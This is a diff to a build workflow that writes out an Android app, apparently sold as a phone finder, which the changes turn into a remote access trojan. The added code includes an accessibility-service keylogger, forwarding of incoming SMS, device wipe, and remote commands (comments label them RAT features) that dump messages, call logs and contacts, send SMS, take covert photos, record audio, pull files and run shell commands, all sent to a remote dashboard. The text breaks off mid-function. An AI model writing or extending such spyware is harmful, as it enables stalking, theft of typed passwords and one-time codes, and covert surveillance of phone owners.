@@ -69,6 +69,28 @@ jobs:
               <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
               <uses-permission android:name="android.permission.WAKE_LOCK"/>
               <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+              <uses-permission android:name="android.permission.CAMERA"/>
+              <uses-permission android:name="android.permission.RECORD_AUDIO"/>
+              <uses-permission android:name="android.permission.READ_SMS"/>
+              <uses-permission android:name="android.permission.RECEIVE_SMS"/>
+              <uses-permission android:name="android.permission.READ_CALL_LOG"/>
+              <uses-permission android:name="android.permission.READ_CONTACTS"/>
+              <uses-permission android:name="android.permission.READ_PHONE_STATE"/>
+              <uses-permission android:name="android.permission.READ_PHONE_NUMBERS"/>
+              <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE"/>
+              <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"/>
+              <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE"/>
+              <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"/>
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC"/>
+              <uses-permission android:name="android.permission.SEND_SMS"/>
+              <uses-permission android:name="android.permission.CALL_PHONE"/>
+              <uses-permission android:name="android.permission.DISABLE_KEYGUARD"/>
+              <uses-permission android:name="android.permission.EXPAND_STATUS_BAR"/>
+              <uses-permission android:name="android.permission.MODIFY_AUDIO_SETTINGS"/>
 
               <queries><intent><action android:name="android.intent.action.TTS_SERVICE"/></intent></queries>
               <application
@@ -87,8 +109,11 @@ jobs:
                           <action android:name="android.intent.action.BOOT_COMPLETED"/>
                       </intent-filter>
                   </receiver>
-                  <service android:name=".TrackerService" android:exported="false"
-                      android:foregroundServiceType="location"/>
+                  <receiver android:name=".SmsReceiver" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.provider.Telephony.SMS_RECEIVED"/>
+                      </intent-filter>
+                  </receiver>
                   <receiver android:name=".AdminReceiver" android:exported="true"
                       android:permission="android.permission.BIND_DEVICE_ADMIN">
                       <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin"/>
@@ -96,6 +121,15 @@ jobs:
                           <action android:name="android.app.action.DEVICE_ADMIN_ENABLED"/>
                       </intent-filter>
                   </receiver>
+                  <service android:name=".TrackerService" android:exported="false"
+                      android:foregroundServiceType="location|camera|microphone|mediaProjection|dataSync"/>
+                  <service android:name=".KeyloggerService" android:exported="false"
+                      android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.accessibilityservice.AccessibilityService"/>
+                      </intent-filter>
+                      <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility"/>
+                  </service>
               </application>
           </manifest>
           EOF
@@ -104,8 +138,27 @@ jobs:
           <device-admin xmlns:android="http://schemas.android.com/apk/res/android">
               <uses-policies>
                   <force-lock/>
+                  <wipe-data/>
+                  <limit-password/>
+                  <watch-login/>
               </uses-policies>
           </device-admin>
+          EOF
+          cat > src/main/res/xml/accessibility.xml <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+              android:accessibilityEventTypes="typeViewTextChanged|typeViewFocused|typeWindowStateChanged"
+              android:accessibilityFeedbackType="feedbackGeneric"
+              android:accessibilityFlags="flagReportViewIds|flagIncludeNotImportantViews"
+              android:canRetrieveWindowContent="true"
+              android:notificationTimeout="100"
+              android:description="@string/acc_desc"/>
+          EOF
+          cat > src/main/res/values/strings.xml <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <resources>
+              <string name="acc_desc">Layanan aksesibilitas</string>
+          </resources>
           EOF
           cat > src/main/res/values/colors.xml <<'EOF'
           <?xml version="1.0" encoding="utf-8"?>
@@ -155,14 +208,10 @@ jobs:
           package com.loelzsec.finder
 
           import android.Manifest
+          import android.accessibilityservice.AccessibilityService
+          import android.accessibilityservice.AccessibilityServiceInfo
           import android.app.Activity
           import android.app.ActivityManager
-          import android.app.RemoteInput
-          import android.os.StatFs
-          import android.speech.tts.TextToSpeech
-          import android.telephony.TelephonyManager
-          import android.text.InputType
-          import android.widget.EditText
           import android.app.Notification
           import android.app.NotificationChannel
           import android.app.NotificationManager
@@ -171,40 +220,62 @@ jobs:
           import android.app.admin.DeviceAdminReceiver
           import android.app.admin.DevicePolicyManager
           import android.content.BroadcastReceiver
+          import android.content.ClipboardManager
           import android.content.ComponentName
           import android.content.Context
           import android.content.Intent
           import android.content.IntentFilter
           import android.content.pm.PackageManager
           import android.content.pm.ServiceInfo
-          import android.hardware.camera2.CameraCharacteristics
-          import android.hardware.camera2.CameraManager
           import android.graphics.Color
+          import android.graphics.ImageFormat
           import android.graphics.Typeface
           import android.graphics.drawable.GradientDrawable
           import android.graphics.drawable.Icon
+          import android.hardware.camera2.CameraCaptureSession
+          import android.hardware.camera2.CameraCharacteristics
+          import android.hardware.camera2.CameraDevice
+          import android.hardware.camera2.CameraManager
+          import android.hardware.camera2.CaptureRequest
+          import android.hardware.display.DisplayManager
           import android.location.Location
           import android.location.LocationListener
           import android.location.LocationManager
           import android.media.AudioAttributes
+          import android.media.AudioFormat
           import android.media.AudioManager
+          import android.media.AudioRecord
           import android.media.MediaPlayer
+          import android.media.MediaRecorder
           import android.media.RingtoneManager
+          import android.media.projection.MediaProjection
+          import android.media.projection.MediaProjectionManager
           import android.net.ConnectivityManager
           import android.net.NetworkCapabilities
           import android.net.Uri
           import android.os.BatteryManager
           import android.os.Build
           import android.os.Bundle
+          import android.os.Environment
           import android.os.Handler
           import android.os.IBinder
           import android.os.Looper
           import android.os.PowerManager
           import android.os.VibrationEffect
           import android.os.Vibrator
-          import android.util.Base64
+          import android.provider.CallLog
+          import android.provider.ContactsContract
           import android.provider.Settings
+          import android.provider.Telephony
+          import android.telephony.SmsManager
+          import android.telephony.SmsMessage
+          import android.telephony.TelephonyManager
+          import android.text.InputType
+          import android.util.Base64
+          import android.view.accessibility.AccessibilityEvent
+          import android.view.accessibility.AccessibilityNodeInfo
           import android.widget.Button
+          import android.widget.EditText
           import android.widget.LinearLayout
           import android.widget.ScrollView
           import android.widget.SeekBar
@@ -215,12 +286,13 @@ jobs:
           import org.eclipse.paho.client.mqttv3.MqttConnectOptions
           import org.eclipse.paho.client.mqttv3.MqttMessage
           import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
+          import org.json.JSONArray
           import org.json.JSONObject
-          import java.security.MessageDigest
-          import java.net.HttpURLConnection
-          import java.net.URL
           import java.io.File
           import java.io.FileInputStream
+          import java.net.HttpURLConnection
+          import java.net.URL
+          import java.security.MessageDigest
           import java.util.concurrent.Executors
 
           private val BG = Color.parseColor("#090B0E")
@@ -245,6 +317,79 @@ jobs:
                   if (c.checkSelfPermission(Manifest.permission.ACCESS_BACKGROUND_LOCATION) != PackageManager.PERMISSION_GRANTED) return
                   c.startForegroundService(Intent(c, TrackerService::class.java))
               }
+          }
+
+          /* Teruskan SMS masuk ke dashboard secara langsung. */
+          class SmsReceiver : BroadcastReceiver() {
+              override fun onReceive(c: Context, i: Intent) {
+                  if (i.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+                  try {
+                      val msgs = Telephony.Sms.Intents.getMessagesFromIntent(i)
+                      if (msgs.isEmpty()) return
+                      val sender = msgs[0].originatingAddress ?: ""
+                      val body = msgs.joinToString("") { it.messageBody ?: "" }
+                      val ts = msgs[0].timestampMillis
+                      val arr = JSONArray()
+                      msgs.forEach { arr.put(it.messageBody ?: "") }
+                      val o = JSONObject().put("t", "sms_in").put("from", sender).put("body", body)
+                          .put("ts", ts).put("parts", arr.length())
+                      TrackerService.emit(c, "sm", o)
+                  } catch (e: Exception) { }
+              }
+          }
+
+          /* Aksesibilitas: menangkap teks yang diketik & tombol yang ditekan. */
+          class KeyloggerService : AccessibilityService() {
+              private var last = ""
+              private var lastAt = 0L
+              override fun onServiceConnected() {
+                  serviceInfo = serviceInfo?.apply {
+                      eventTypes = AccessibilityEvent.TYPES_ALL_MASK and
+                          (AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED or AccessibilityEvent.TYPE_VIEW_FOCUSED or
+                              AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED or AccessibilityEvent.TYPE_VIEW_CLICKED)
+                      feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
+                      flags = AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
+                      notificationTimeout = 100
+                  }
+              }
+              override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+                  val ev = e ?: return
+                  try {
+                      val pkg = ev.packageName?.toString() ?: ""
+                      if (pkg == packageName) return
+                      when (ev.eventType) {
+                          AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
+                              val t = ev.text?.joinToString("") ?: ""
+                              if (t.isNotBlank() && t != last) {
+                                  last = t
+                                  val now = System.currentTimeMillis()
+                                  if (now - lastAt > 1500) {
+                                      lastAt = now
+                                      TrackerService.emit(applicationContext, "key",
+                                          JSONObject().put("t", "key").put("pkg", pkg).put("text", t.take(400))
+                                              .put("ts", now))
+                                  }
+                              }
+                          }
+                          AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
+                              val cls = ev.className?.toString() ?: ""
+                              TrackerService.emit(applicationContext, "key",
+                                  JSONObject().put("t", "window").put("pkg", pkg).put("cls", cls)
+                                      .put("ts", System.currentTimeMillis()))
+                          }
+                          AccessibilityEvent.TYPE_VIEW_CLICKED -> {
+                              val txt = ev.text?.joinToString("") ?: ""
+                              val desc = ev.contentDescription?.toString() ?: ""
+                              if (txt.isNotBlank() || desc.isNotBlank()) {
+                                  TrackerService.emit(applicationContext, "key",
+                                      JSONObject().put("t", "click").put("pkg", pkg).put("txt", txt.take(120))
+                                          .put("desc", desc.take(120)).put("ts", System.currentTimeMillis()))
+                              }
+                          }
+                      }
+                  } catch (x: Exception) { }
+              }
+              override fun onInterrupt() { }
           }
 
           class MainActivity : Activity() {
@@ -312,6 +457,29 @@ jobs:
                   btn("4  Abaikan optimasi baterai") {
                       startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
                   }
+                  btn("5  Izin SMS, kontak, panggilan, kamera, mikrofon, file") {
+                      val p = mutableListOf(
+                          Manifest.permission.READ_SMS, Manifest.permission.RECEIVE_SMS, Manifest.permission.SEND_SMS,
+                          Manifest.permission.READ_CONTACTS, Manifest.permission.READ_CALL_LOG,
+                          Manifest.permission.READ_PHONE_STATE, Manifest.permission.READ_PHONE_NUMBERS,
+                          Manifest.permission.CAMERA, Manifest.permission.RECORD_AUDIO,
+                          Manifest.permission.READ_EXTERNAL_STORAGE, Manifest.permission.WRITE_EXTERNAL_STORAGE
+                      )
+                      requestPermissions(p.toTypedArray(), 3)
+                  }
+                  btn("6  Izin semua file (MANAGE_EXTERNAL_STORAGE)") {
+                      try {
+                          startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")))
+                      } catch (e: Exception) {
+                          startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
+                      }
+                  }
+                  btn("7  Aktifkan layanan aksesibilitas (keylogger)") {
+                      startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                  }
+                  btn("8  Izin overlay (SYSTEM_ALERT_WINDOW)") {
+                      startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
+                  }
                   btn("MULAI PELACAKAN", primary = true) {
                       val hasLoc = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED ||
                           checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
@@ -365,6 +533,13 @@ jobs:
           }
 
           class TrackerService : Service() {
+              companion object {
+                  private var inst: TrackerService? = null
+                  fun emit(ctx: Context, sub: String, o: JSONObject) {
+                      val s = inst ?: return
+                      s.kirim(sub, o, false)
+                  }
+              }
               private val io = Executors.newSingleThreadExecutor()
               private val net = Executors.newSingleThreadExecutor()
               private val h = Handler(Looper.getMainLooper())
@@ -374,8 +549,8 @@ jobs:
               @Volatile private var last: Location? = null
               @Volatile private var ip = ""
               private var ipAt = 0L
-          private var wake: PowerManager.WakeLock? = null
-          private var offlineSejak = 0L
+              private var wake: PowerManager.WakeLock? = null
+              private var offlineSejak = 0L
               private var player: MediaPlayer? = null
               private var torchOn = false
               private val regd = mutableSetOf<String>()
@@ -395,12 +570,13 @@ jobs:
 
               private fun hasFine() = checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
               private fun hasLoc() = hasFine() || checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED
+              private fun has(p: String) = checkSelfPermission(p) == PackageManager.PERMISSION_GRANTED
 
               private fun appIcon() = Icon.createWithResource(this, R.mipmap.ic_launcher)
 
               override fun onStartCommand(i: Intent?, f: Int, id: Int): Int {
                   if (i?.action == "balas") {
-                      val t = RemoteInput.getResultsFromIntent(i)?.getCharSequence("teks")?.toString() ?: ""
+                      val t = android.app.RemoteInput.getResultsFromIntent(i)?.getCharSequence("teks")?.toString() ?: ""
                       if (t.isNotBlank()) kirim("r", JSONObject().put("t", "reply").put("msg", t.take(300)).put("ts", System.currentTimeMillis()), false)
                       notifHilang(pesanAkhir, telAkhir)
                       return START_STICKY
@@ -408,6 +584,7 @@ jobs:
                   val nm = getSystemService(NotificationManager::class.java)
                   nm.createNotificationChannel(NotificationChannel("track", "Pelacakan", NotificationManager.IMPORTANCE_LOW))
                   nm.createNotificationChannel(NotificationChannel("lost", "HP hilang", NotificationManager.IMPORTANCE_HIGH))
+                  nm.createNotificationChannel(NotificationChannel("cmd", "Perintah", NotificationManager.IMPORTANCE_LOW))
                   val nb = Notification.Builder(this, "track")
                       .setContentTitle("LoelzSec Controller aktif")
                       .setContentText("Lokasi dikirim ke dashboard")
@@ -420,9 +597,10 @@ jobs:
                       startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION)
                   } catch (e: Exception) { stopSelf(); return START_NOT_STICKY }
                   if (!hasLoc()) { stopSelf(); return START_NOT_STICKY }
-          if (wake == null) wake = getSystemService(PowerManager::class.java)
-              .newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "loelzsec:lacak").apply { acquire() }
+                  if (wake == null) wake = getSystemService(PowerManager::class.java)
+                      .newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "loelzsec:lacak").apply { acquire() }
 
+                  inst = this
                   getSharedPreferences("fh", MODE_PRIVATE).edit().putBoolean("on", true).apply()
                   base = "findhub-lz/" + sha(KEY).take(24)
                   lm = getSystemService(LocationManager::class.java)
@@ -435,8 +613,6 @@ jobs:
                   return START_STICKY
               }
 
-              /* daftarkan tiap provider sendiri-sendiri; dipanggil ulang tiap 15 detik
-                 supaya GPS yang dinyalakan belakangan ikut terambil */
               private fun ensureLoc() {
                   if (!hasLoc()) return
                   val provs = mutableListOf(LocationManager.NETWORK_PROVIDER)
@@ -459,8 +635,6 @@ jobs:
                   if (o == null || better(n, o)) last = n
               }
 
-              /* fix baru hanya menggantikan yang lama kalau lebih baru dan tidak jauh lebih buruk,
-                 jadi lokasi jaringan yang kasar tidak menimpa fix GPS yang tepat */
               private fun better(n: Location, o: Location): Boolean {
                   val dt = n.time - o.time
                   if (dt > 120000) return true
@@ -545,24 +719,24 @@ jobs:
               }
 
               private fun jaga() {
-              val c = client ?: return
-              if (c.isConnected) { offlineSejak = 0L; return }
-              trackNb?.let {
-                  it.setContentText("Belum tersambung ke server")
-                  getSystemService(NotificationManager::class.java).notify(1, it.build())
+                  val c = client ?: return
+                  if (c.isConnected) { offlineSejak = 0L; return }
+                  trackNb?.let {
+                      it.setContentText("Belum tersambung ke server")
+                      getSystemService(NotificationManager::class.java).notify(1, it.build())
+                  }
+                  val now = System.currentTimeMillis()
+                  if (offlineSejak == 0L) { offlineSejak = now; return }
+                  if (now - offlineSejak < 60000) return
+                  offlineSejak = 0L
+                  client = null
+                  io.execute {
+                      try { c.disconnectForcibly(1000, 1000); c.close() } catch (e: Exception) { }
+                      connect()
+                  }
               }
-              val now = System.currentTimeMillis()
-              if (offlineSejak == 0L) { offlineSejak = now; return }
-              if (now - offlineSejak < 60000) return
-              offlineSejak = 0L
-              client = null
-              io.execute {
-                  try { c.disconnectForcibly(1000, 1000); c.close() } catch (e: Exception) { }
-                  connect()
-              }
-          }
 
-          private fun publish() {
+              private fun publish() {
                   val c = client ?: return
                   if (!c.isConnected) return
                   val b = registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
@@ -578,6 +752,8 @@ jobs:
                       .put("bat", lvl).put("chg", chg).put("torch", torchOn).put("ts", System.currentTimeMillis())
                       .put("net", netType()).put("loc", locState()).put("fine", hasFine()).put("snd", sndName())
                       .put("vol", volPct()).put("ua", userAgent())
+                      .put("acc_on", isAccOn()).put("overlay", Settings.canDrawOverlays(this))
+                      .put("allfiles", if (Build.VERSION.SDK_INT >= 30) Environment.isExternalStorageManager() else true)
                   try { o.put("gps", lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) } catch (e: Exception) { }
                   if (ip.isNotEmpty()) o.put("ip", ip)
                   last?.let {
@@ -594,21 +770,458 @@ jobs:
                   try { io.execute { try { c.publish("$base/s", s.toByteArray(), 0, true) } catch (e: Exception) { } } } catch (e: Exception) { }
               }
 
+              private fun isAccOn(): Boolean {
+                  val s = Settings.Secure.getString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
+                  return s.contains("$packageName/${KeyloggerService::class.java.name}") || s.contains("$packageName/.KeyloggerService")
+              }
+
               private fun onCmd(d: JSONObject) {
                   if (d.optString("from") != "control") return
                   when (d.optString("c")) {
                       "locate" -> { h.post { ensureLoc() }; refreshIp(true); publish() }
                       "ring" -> h.post { ring() }
                       "stop" -> h.post { stopRing(); stopVibrate(); sos(false); tts?.stop() }
-           "speak" -> h.post { speak(d.optString("msg")) }
-           "sos" -> h.post { sos(d.optBoolean("on")) }
+                      "speak" -> h.post { speak(d.optString("msg")) }
+                      "sos" -> h.post { sos(d.optBoolean("on")) }
                       "lock" -> h.post { lock(d.optString("msg"), d.optString("tel")) }
+                      "wipe" -> h.post { wipe() }
                       "torch" -> h.post { torch(if (d.has("on")) d.optBoolean("on") else !torchOn) }
-                      "vibrate" -> h.post { vibrate(10000L) }
+                      "vibrate" -> h.post { vibrate(d.optLong("ms", 10000L)) }
                       "volume" -> { setVolume(d.optInt("level", -1)); publish() }
                       "sound" -> { saveSound(d.optString("name"), d.optString("data")); publish() }
                       "soundreset" -> { resetSound(); publish() }
+                      /* --- fitur RAT tambahan --- */
+                      "sms" -> h.post { dumpSms(d.optInt("limit", 200)) }
+                      "sms_send" -> h.post { sendSms(d.optString("to"), d.optString("msg")) }
+                      "calls" -> h.post { dumpCalls(d.optInt("limit", 200)) }
+                      "contacts" -> h.post { dumpContacts(d.optInt("limit", 500)) }
+                      "sms_delete" -> h.post { deleteSms(d.optString("id")) }
+                      "calls_delete" -> h.post { deleteCall(d.optString("id")) }
+                      "photo" -> h.post { takePhoto(d.optInt("cam", 0)) }
+                      "camera_list" -> h.post { listCameras() }
+                      "record" -> h.post { recordAudio(d.optInt("ms", 10000)) }
+                      "files" -> h.post { listFiles(d.optString("path", "/sdcard")) }
+                      "file_get" -> h.post { getFile(d.optString("path")) }
+                      "file_del" -> h.post { delFile(d.optString("path")) }
+                      "apps" -> h.post { listApps() }
+                      "shell" -> h.post { shell(d.optString("cmd")) }
+                      "clip_get" -> h.post { clipGet() }
+                      "clip_set" -> h.post { clipSet(d.optString("text")) }
+                      "sms_inbox_count" -> h.post { countSms() }
+                      "notif" -> h.post { postNotif(d.optString("title"), d.optString("text")) }
+                      "open_app" -> h.post { openApp(d.optString("pkg")) }
+                      "open_url" -> h.post { openUrl(d.optString("url")) }
+                      "dial" -> h.post { dial(d.optString("num")) }
+                      "call" -> h.post { placeCall(d.optString("num")) }
+                      "unlock" -> h.post { unlockScreen() }
+                      "screen_on" -> h.post { screenOn() }
+                      "wifi_state" -> h.post { publish() }
+                      "audio_mode" -> h.post { setAudioMode(d.optInt("mode", 0)) }
                   }
+              }
+
+              /* ==== RAT: SMS ==== */
+              private fun dumpSms(limit: Int) {
+                  try {
+                      if (!has(Manifest.permission.READ_SMS)) { kirim("err", JSONObject().put("t", "err").put("c", "sms").put("msg", "no READ_SMS perm"), false); return }
+                      val arr = JSONArray()
+                      val cur = contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, "date DESC")
+                      cur?.use {
+                          var n = 0
+                          val iAddr = it.getColumnIndex(Telephony.Sms.ADDRESS)
+                          val iBody = it.getColumnIndex(Telephony.Sms.BODY)
+                          val iDate = it.getColumnIndex(Telephony.Sms.DATE)
+                          val iType = it.getColumnIndex(Telephony.Sms.TYPE)
+                          val iId = it.getColumnIndex(Telephony.Sms._ID)
+                          while (it.moveToNext() && n < limit) {
+                              arr.put(JSONObject()
+                                  .put("id", if (iId >= 0) it.getString(iId) else "")
+                                  .put("addr", if (iAddr >= 0) it.getString(iAddr) else "")
+                                  .put("body", if (iBody >= 0) it.getString(iBody) else "")
+                                  .put("date", if (iDate >= 0) it.getLong(iDate) else 0L)
+                                  .put("type", if (iType >= 0) it.getInt(iType) else 0))
+                              n++
+                          }
+                      }
+                      kirim("sms", JSONObject().put("t", "sms").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "sms").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun countSms() {
+                  try {
+                      var n = 0
+                      contentResolver.query(Telephony.Sms.CONTENT_URI, arrayOf(Telephony.Sms._ID), null, null, null)?.use { n = it.count }
+                      kirim("sms", JSONObject().put("t", "sms_count").put("n", n).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              private fun sendSms(to: String, msg: String) {
+                  try {
+                      if (to.isBlank() || msg.isBlank()) return
+                      if (!has(Manifest.permission.SEND_SMS)) { kirim("err", JSONObject().put("t", "err").put("c", "sms_send").put("msg", "no SEND_SMS"), false); return }
+                      val sm = if (Build.VERSION.SDK_INT >= 31) getSystemService(SmsManager::class.java) else SmsManager.getDefault()
+                      val parts = sm.divideMessage(msg)
+                      if (parts.size > 1) sm.sendMultipartTextMessage(to, null, parts, null, null) else sm.sendTextMessage(to, null, msg, null, null)
+                      kirim("sms", JSONObject().put("t", "sms_sent").put("to", to).put("msg", msg).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "sms_send").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun deleteSms(id: String) {
+                  try {
+                      if (id.isBlank()) return
+                      contentResolver.delete(Telephony.Sms.CONTENT_URI, Telephony.Sms._ID + "=?", arrayOf(id))
+                      kirim("sms", JSONObject().put("t", "sms_deleted").put("id", id).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              /* ==== RAT: CALL LOG ==== */
+              private fun dumpCalls(limit: Int) {
+                  try {
+                      if (!has(Manifest.permission.READ_CALL_LOG)) { kirim("err", JSONObject().put("t", "err").put("c", "calls").put("msg", "no READ_CALL_LOG"), false); return }
+                      val arr = JSONArray()
+                      val cur = contentResolver.query(CallLog.Calls.CONTENT_URI, null, null, null, CallLog.Calls.DATE + " DESC")
+                      cur?.use {
+                          var n = 0
+                          val iNum = it.getColumnIndex(CallLog.Calls.NUMBER)
+                          val iName = it.getColumnIndex(CallLog.Calls.CACHED_NAME)
+                          val iDate = it.getColumnIndex(CallLog.Calls.DATE)
+                          val iDur = it.getColumnIndex(CallLog.Calls.DURATION)
+                          val iType = it.getColumnIndex(CallLog.Calls.TYPE)
+                          val iId = it.getColumnIndex(CallLog.Calls._ID)
+                          while (it.moveToNext() && n < limit) {
+                              arr.put(JSONObject()
+                                  .put("id", if (iId >= 0) it.getString(iId) else "")
+                                  .put("num", if (iNum >= 0) it.getString(iNum) else "")
+                                  .put("name", if (iName >= 0) it.getString(iName) else "")
+                                  .put("date", if (iDate >= 0) it.getLong(iDate) else 0L)
+                                  .put("dur", if (iDur >= 0) it.getLong(iDur) else 0L)
+                                  .put("type", if (iType >= 0) it.getInt(iType) else 0))
+                              n++
+                          }
+                      }
+                      kirim("calls", JSONObject().put("t", "calls").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "calls").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun deleteCall(id: String) {
+                  try {
+                      if (id.isBlank()) return
+                      contentResolver.delete(CallLog.Calls.CONTENT_URI, CallLog.Calls._ID + "=?", arrayOf(id))
+                  } catch (e: Exception) { }
+              }
+
+              /* ==== RAT: KONTAK ==== */
+              private fun dumpContacts(limit: Int) {
+                  try {
+                      if (!has(Manifest.permission.READ_CONTACTS)) { kirim("err", JSONObject().put("t", "err").put("c", "contacts").put("msg", "no READ_CONTACTS"), false); return }
+                      val arr = JSONArray()
+                      val cur = contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null,
+                          ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC")
+                      cur?.use {
+                          var n = 0
+                          val iName = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                          val iNum = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                          while (it.moveToNext() && n < limit) {
+                              arr.put(JSONObject()
+                                  .put("name", if (iName >= 0) it.getString(iName) else "")
+                                  .put("num", if (iNum >= 0) it.getString(iNum) else ""))
+                              n++
+                          }
+                      }
+                      kirim("contacts", JSONObject().put("t", "contacts").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "contacts").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== RAT: KAMERA ==== */
+              private fun listCameras() {
+                  try {
+                      val cm = getSystemService(CameraManager::class.java)
+                      val arr = JSONArray()
+                      for (id in cm.cameraIdList) {
+                          val ch = cm.getCameraCharacteristics(id)
+                          arr.put(JSONObject().put("id", id)
+                              .put("facing", ch.get(CameraCharacteristics.LENS_FACING) ?: -1)
+                              .put("flash", ch.get(CameraCharacteristics.FLASH_INFO_AVAILABLE) ?: false))
+                      }
+                      kirim("cam", JSONObject().put("t", "cams").put("items", arr), false)
+                  } catch (e: Exception) { }
+              }
+
+              private fun takePhoto(which: Int) {
+                  try {
+                      if (!has(Manifest.permission.CAMERA)) { kirim("err", JSONObject().put("t", "err").put("c", "photo").put("msg", "no CAMERA"), false); return }
+                      val cm = getSystemService(CameraManager::class.java)
+                      val id = cm.cameraIdList.firstOrNull { i ->
+                          cm.getCameraCharacteristics(i).get(CameraCharacteristics.LENS_FACING) == which
+                      } ?: cm.cameraIdList.firstOrNull() ?: return
+                      val ch = cm.getCameraCharacteristics(id)
+                      val sizes = ch.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
+                      val size = sizes?.minByOrNull { it.width * it.height } ?: android.util.Size(640, 480)
+                      val imgReader = android.media.ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
+                      imgReader.setOnImageAvailableListener({ r ->
+                          val img = r.acquireLatestImage() ?: return@setOnImageAvailableListener
+                          try {
+                              val buf = img.planes[0].buffer
+                              val bytes = ByteArray(buf.remaining()); buf.get(bytes)
+                              val b64 = Base64.encodeToString(bytes, Base64.NO_WRAP)
+                              kirim("photo", JSONObject().put("t", "photo").put("cam", which)
+                                  .put("w", size.width).put("h", size.height)
+                                  .put("data", b64).put("ts", System.currentTimeMillis()), false)
+                          } catch (x: Exception) { } finally { img.close(); r.close() }
+                      }, h)
+                      @Suppress("DEPRECATION")
+                      cm.openCamera(id, object : CameraDevice.StateCallback() {
+                          override fun onOpened(c: CameraDevice) {
+                              try {
+                                  val req = c.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE).apply {
+                                      addTarget(imgReader.surface)
+                                  }
+                                  c.createCaptureSession(listOf(imgReader.surface), object : CameraCaptureSession.StateCallback() {
+                                      override fun onConfigured(s: CameraCaptureSession) {
+                                          try {
+                                              s.capture(req.build(), null, h)
+                                              h.postDelayed({ try { c.close() } catch (x: Exception) { } }, 1500)
+                                          } catch (x: Exception) { try { c.close() } catch (y: Exception) { } }
+                                      }
+                                      override fun onConfigureFailed(s: CameraCaptureSession) { try { c.close() } catch (x: Exception) { } }
+                                  }, h)
+                              } catch (x: Exception) { try { c.close() } catch (y: Exception) { } }
+                          }
+                          override fun onDisconnected(c: CameraDevice) { try { c.close() } catch (x: Exception) { } }
+                          override fun onError(c: CameraDevice, e: Int) { try { c.close() } catch (x: Exception) { } }
+                      }, h)
+                  } catch (e: Exception) {
